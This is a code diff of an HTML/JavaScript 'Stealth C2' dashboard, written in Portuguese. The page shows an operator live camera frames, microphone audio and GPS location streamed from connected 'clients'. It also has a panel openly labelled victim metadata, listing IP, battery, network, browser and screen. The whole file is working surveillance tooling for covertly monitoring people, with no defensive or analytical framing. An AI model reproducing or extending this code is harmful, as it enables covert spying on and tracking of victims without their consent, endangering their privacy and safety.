@@ -2,6 +2,7 @@
 <html lang="pt-BR">
 <head>
     <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Stealth C2 - Dashboard</title>
     <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" />
     <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
@@ -14,22 +15,32 @@
         .client-card:hover { background: #444; }
         .client-card.offline { border-left-color: #f44336; opacity: 0.7; }
         .client-card.active { border-left-color: #00e676; background: #2a3b2a; }
-        
+
         .video-feed { width: 100%; aspect-ratio: 16/9; background: #000; display: flex; justify-content: center; align-items: center; position: relative; border-radius: 4px; overflow: hidden; }
         .video-feed img { max-width: 100%; max-height: 100%; object-fit: contain; display: none; }
         #noSignal { color: #666; font-size: 0.9em; text-align: center; }
-        
+
         #map { height: 400px; width: 100%; border-radius: 8px; }
         .stat-grid { display: grid; grid-template-columns: repeat(2, 1fr); gap: 10px; margin-top: 10px; }
         .stat-item { background: #222; padding: 8px; border-radius: 4px; font-size: 0.9em; }
         .stat-label { color: #aaa; font-size: 0.8em; }
         .stat-value { color: #fff; font-weight: bold; word-break: break-all; }
+
+        .audio-box { display: flex; align-items: center; gap: 10px; margin-top: 10px; }
+        .audio-box audio { flex: 1; height: 34px; }
+        .badge-live { display: inline-block; padding: 2px 8px; border-radius: 10px; font-size: 0.75em; background: #333; color: #888; }
+        .badge-live.on { background: #14532d; color: #86efac; }
+        .aviso { background: #7f1d1d; color: #fff; padding: 10px; border-radius: 6px; margin-bottom: 12px; font-size: 0.9em; display: none; }
+        @media (max-width: 900px) { .container { grid-template-columns: 1fr; } }
     </style>
 </head>
 <body>
     <h1 style="text-align: center;">👁️ Stealth C2 Dashboard</h1>
-    
+
+    <div id="avisoWs" class="aviso">Sem conexão com o servidor — tentando reconectar...</div>
+
     <div class="container">
+        <!-- Coluna Esquerda: Vídeo e Mapa -->
         <div>
             <div class="panel" style="margin-bottom: 20px;">
                 <h2>📹 Feed ao Vivo <span id="selectedClientName" style="font-size: 0.5em; color: #888;"></span></h2>
@@ -37,4 +48,333 @@
                     <img id="liveVideo" src="" alt="Aguardando sinal...">
                     <div id="noSignal">Aguardando Sinal...<br><small>Selecione um cliente ou aguarde a conexão automática</small></div>
                 </div>
-                <div style="text-align: center; margin-top: 10px; font-size: 0.8em
+                <div style="text-align: center; margin-top: 10px; font-size: 0.8em; color: #888;">
+                    Última atualização: <span id="lastFrameTime">Nunca</span>
+                </div>
+            </div>
+
+            <div class="panel">
+                <h2>📍 Localização GPS</h2>
+                <div id="map"></div>
+            </div>
+        </div>
+
+        <!-- Coluna Direita: Clientes e Metadados -->
+        <div>
+            <div class="panel" style="margin-bottom: 20px;">
+                <h2>👥 Clientes Ativos <span id="qtdClientes" style="font-size: 0.5em; color: #888;"></span></h2>
+                <div id="clientList">
+                    <p style="color: #888;">Nenhum cliente detectado.</p>
+                </div>
+            </div>
+
+            <div class="panel" style="margin-bottom: 20px;">
+                <h2>🎙️ Áudio do Microfone <span id="audioStatus" class="badge-live">sem sinal</span></h2>
+                <div class="audio-box">
+                    <audio id="audioFeed" controls autoplay playsinline></audio>
+                    <button type="button" id="btnAtivarAudio" style="padding:8px 12px;border-radius:6px;border:0;background:#2563eb;color:#fff;cursor:pointer;font-weight:600;">
+                        Ativar áudio
+                    </button>
+                </div>
+                <div style="font-size: 0.8em; color: #888; margin-top: 6px;">
+                    Clique em “Ativar áudio” uma vez (o navegador exige um clique para liberar som).
+                </div>
+            </div>
+
+            <div class="panel">
+                <h2>📊 Metadados da Vítima</h2>
+                <div class="stat-grid" id="metaGrid">
+                    <div class="stat-item"><div class="stat-label">ID</div><div class="stat-value" id="metaId">-</div></div>
+                    <div class="stat-item"><div class="stat-label">IP</div><div class="stat-value" id="metaIp">-</div></div>
+                    <div class="stat-item"><div class="stat-label">Bateria</div><div class="stat-value" id="metaBattery">-</div></div>
+                    <div class="stat-item"><div class="stat-label">Rede</div><div class="stat-value" id="metaNetwork">-</div></div>
+                    <div class="stat-item"><div class="stat-label">Navegador</div><div class="stat-value" id="metaBrowser">-</div></div>
+                    <div class="stat-item"><div class="stat-label">Tela</div><div class="stat-value" id="metaScreen">-</div></div>
+                    <div class="stat-item"><div class="stat-label">Último Visto</div><div class="stat-value" id="metaLastSeen">-</div></div>
+                    <div class="stat-item"><div class="stat-label">GPS</div><div class="stat-value" id="metaCoords">-</div></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        let map, marker;
+        let selectedClientId = null;
+        let ws;
+        const clientes = new Map();      // id -> estado mais recente
+        const audioQueue = [];           // urls de chunks de áudio pendentes
+        let tocandoAudio = false;
+        let audioAtivo = false;
+
+        const audioFeed = document.getElementById('audioFeed');
+        const audioStatus = document.getElementById('audioStatus');
+
+        // ---------- MAPA ----------
+        function initMap() {
+            map = L.map('map').setView([-23.5505, -46.6333], 13); // Default: São Paulo
+            L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png', {
+                attribution: '&copy; OpenStreetMap contributors'
+            }).addTo(map);
+        }
+
+        // ---------- WEBSOCKET ----------
+        function connectWebSocket() {
+            const protocol = location.protocol === 'https:' ? 'wss' : 'ws';
+            ws = new WebSocket(`${protocol}://${location.host}`);
+
+            ws.onopen = () => {
+                console.log('Conectado ao C2');
+                document.getElementById('avisoWs').style.display = 'none';
+            };
+
+            ws.onmessage = (event) => {
+                let data;
+                try { data = JSON.parse(event.data); } catch (e) { return; }
+
+                switch (data.type) {
+                    case 'INIT':
+                        (data.clients || []).forEach(c => clientes.set(c.id, c));
+                        renderClientList();
+                        atualizarSelecionado();
+                        break;
+                    case 'TELEMETRY':
+                        if (data.payload) {
+                            clientes.set(data.payload.id, data.payload);
+                            renderClientList();
+                            if (data.payload.id === selectedClientId) atualizarSelecionado();
+                        }
+                        break;
+                    case 'NEW_FRAME':
+                        onNewFrame(data);
+                        break;
+                    case 'AUDIO':
+                        onAudio(data);
+                        break;
+                }
+            };
+
+            ws.onclose = () => {
+                console.log('Desconectado. Tentando reconectar...');
+                document.getElementById('avisoWs').style.display = 'block';
+                setTimeout(connectWebSocket, 3000);
+            };
+
+            ws.onerror = () => {};
+        }
+
+        // ---------- CLIENTES ----------
+        function online(client) {
+            return (Date.now() - (client.lastSeen || 0)) < 45000; // 45s sem telemetria = offline
+        }
+
+        function renderClientList() {
+            const list = document.getElementById('clientList');
+            const arr = Array.from(clientes.values()).sort((a, b) => (b.lastSeen || 0) - (a.lastSeen || 0));
+            document.getElementById('qtdClientes').textContent = `(${arr.length})`;
+
+            if (!arr.length) {
+                list.innerHTML = '<p style="color: #888;">Nenhum cliente detectado.</p>';
+                return;
+            }
+
+            list.innerHTML = '';
+            arr.forEach(client => {
+                const isOnline = online(client);
+                const isActive = (client.id === selectedClientId);
+
+                const div = document.createElement('div');
+                div.className = `client-card ${isOnline ? '' : 'offline'} ${isActive ? 'active' : ''}`;
+                div.setAttribute('data-id', client.id);
+
+                div.innerHTML = `
+                    <strong>${client.id}</strong>
+                    <div style="font-size: 0.85em; color: #ddd; margin-top: 2px;">IP: ${client.ip || '—'}</div>
+                    <div style="font-size: 0.8em; color: #aaa;">
+                        ${isOnline ? '🟢 Online' : '🔴 Offline'} | ${client.lastSeen ? new Date(client.lastSeen).toLocaleTimeString() : '—'}
+                        ${client.lastFrameUrl ? ' | 📷' : ''}${client.lastAudioUrl ? ' | 🎙️' : ''}
+                    </div>
+                `;
+                div.onclick = () => selectClient(client.id);
+                list.appendChild(div);
+            });
+
+            autoSelectFirstClient();
+        }
+
+        function selectClient(clientId) {
+            selectedClientId = clientId;
+            document.getElementById('selectedClientName').textContent = `(${clientId})`;
+
+            // desbloqueia o áudio com o clique do usuário
+            if (!audioAtivo) ativarAudio();
+
+            document.querySelectorAll('.client-card').forEach(card => {
+                card.classList.toggle('active', card.getAttribute('data-id') === clientId);
+            });
+
+            // Mostra imediatamente o último frame conhecido do cliente
+            const client = clientes.get(clientId);
+            audioQueue.length = 0;
+            if (client && client.lastFrameUrl) {
+                mostrarFrame(client.lastFrameUrl);
+            }
+            if (client) atualizarSelecionado();
+        }
+
+        function autoSelectFirstClient() {
+            if (selectedClientId) return;
+            const cards = document.querySelectorAll('.client-card');
+            if (!cards.length) return;
+            const primeiroOnline = Array.from(cards).find(c => !c.classList.contains('offline')) || cards[0];
+            const id = primeiroOnline.getAttribute('data-id');
+            if (id) selectClient(id);
+        }
+
+        // ---------- METADADOS ----------
+        function atualizarSelecionado() {
+            const client = clientes.get(selectedClientId);
+            if (!client) return;
+
+            document.getElementById('metaId').textContent = client.id || '-';
+            document.getElementById('metaIp').textContent = client.ip || '-';
+
+            const bat = client.meta && client.meta.battery;
+            document.getElementById('metaBattery').textContent = bat
+                ? `${Math.round(bat.level * 100)}% (${bat.charging ? 'Carregando' : 'Descarregando'})`
+                : 'N/A';
+
+            document.getElementById('metaNetwork').textContent =
+                (client.meta && client.meta.network && client.meta.network.effectiveType) || 'N/A';
+
+            document.getElementById('metaBrowser').textContent =
+                (client.meta && client.meta.userAgent) ? client.meta.userAgent.substring(0, 40) + '...' : 'N/A';
+
+            document.getElementById('metaScreen').textContent =
+                (client.meta && client.meta.screen) ? `${client.meta.screen.width}x${client.meta.screen.height}` : 'N/A';
+
+            document.getElementById('metaLastSeen').textContent =
+                client.lastSeen ? new Date(client.lastSeen).toLocaleTimeString() : '-';
+
+            document.getElementById('metaCoords').textContent =
+                client.coords ? `${Number(client.coords.lat).toFixed(5)}, ${Number(client.coords.lng).toFixed(5)}` : '-';
+
+            // Mapa
+            if (client.coords) {
+                const lat = client.coords.lat;
+                const lng = client.coords.lng;
+                if (!marker) {
+                    marker = L.marker([lat, lng]).addTo(map).bindPopup(client.id);
+                } else {
+                    marker.setLatLng([lat, lng]);
+                }
+                map.panTo([lat, lng]);
+            }
+        }
+
+        // ---------- VÍDEO ----------
+        function mostrarFrame(url) {
+            const img = document.getElementById('liveVideo');
+            const noSignal = document.getElementById('noSignal');
+            img.style.display = 'block';
+            noSignal.style.display = 'none';
+            img.src = url + '?t=' + Date.now();   // cache buster
+            document.getElementById('lastFrameTime').textContent = new Date().toLocaleTimeString();
+        }
+
+        function onNewFrame(data) {
+            // guarda o último frame no estado do cliente
+            const client = clientes.get(data.clientId);
+            if (client) {
+                client.lastFrameUrl = data.url;
+                client.lastFrameTs = data.timestamp;
+            }
+            if (data.clientId === selectedClientId) {
+                mostrarFrame(data.url);
+            }
+        }
+
+        // ---------- ÁUDIO ----------
+        function ativarAudio() {
+            audioAtivo = true;
+            // toca um trecho mudo só para desbloquear o elemento de áudio no navegador
+            audioFeed.muted = true;
+            const p = audioFeed.play();
+            if (p && p.then) {
+                p.then(() => { audioFeed.pause(); audioFeed.muted = false; })
+                 .catch(() => { audioFeed.muted = false; });
+            } else {
+                audioFeed.muted = false;
+            }
+        }
+
+        function onAudio(data) {
+            const client = clientes.get(data.clientId);
+            if (client) {
+                client.lastAudioUrl = data.url;
+                client.lastAudioTs = data.timestamp;
+            }
+            if (data.clientId !== selectedClientId) return;
+            audioQueue.push(data.url);
+            if (audioQueue.length > 10) audioQueue.shift(); // não atrasa: descarta os mais antigos
+            if (!tocandoAudio) tocarProximoAudio();
+        }
+
+        function tocarProximoAudio() {
+            if (!audioQueue.length) {
+                tocandoAudio = false;
+                audioStatus.textContent = 'sem sinal';
+                audioStatus.classList.remove('on');
+                return;
+            }
+            tocandoAudio = true;
+            const url = audioQueue.shift();
+            audioFeed.src = url;
+            audioStatus.textContent = 'ao vivo';
+            audioStatus.classList.add('on');
+            const p = audioFeed.play();
+            if (p && p.catch) {
+                p.catch(() => {
+                    // autoplay bloqueado: mantém o botão para o usuário liberar
+                    tocandoAudio = false;
+                    audioStatus.textContent = 'clique em Ativar áudio';
+                    audioStatus.classList.remove('on');
+                });
+            }
+        }
+
+        audioFeed.addEventListener('ended', () => {
+            tocandoAudio = false;
+            tocarProximoAudio();
+        });
+
+        document.getElementById('btnAtivarAudio').addEventListener('click', () => {
+            ativarAudio();
+            if (!tocandoAudio && audioQueue.length) tocarProximoAudio();
+        });
+
+        // ---------- POLLING DE APOIO ----------
+        // Se o WS cair ou o dashboard abrir antes de um TELEMETRY, busca a lista
+        // atualizada a cada 5s (também mantém o status online/offline correto).
+        async function sincronizarClientes() {
+            try {
+                const resp = await fetch('/api/clients');
+                const arr = await resp.json();
+                arr.forEach(c => {
+                    const atual = clientes.get(c.id) || {};
+                    clientes.set(c.id, Object.assign({}, atual, c));
+                });
+                renderClientList();
+                atualizarSelecionado();
+                const client = clientes.get(selectedClientId);
+                if (client && client.lastFrameUrl) mostrarFrame(client.lastFrameUrl);
+            } catch (e) { /* servidor fora do ar */ }
+        }
+
+        // ---------- INICIALIZAÇÃO ----------
+        initMap();
+        connectWebSocket();
+        sincronizarClientes();
+        setInterval(sincronizarClientes, 5000);
+    </script>
+</body>
+</html>
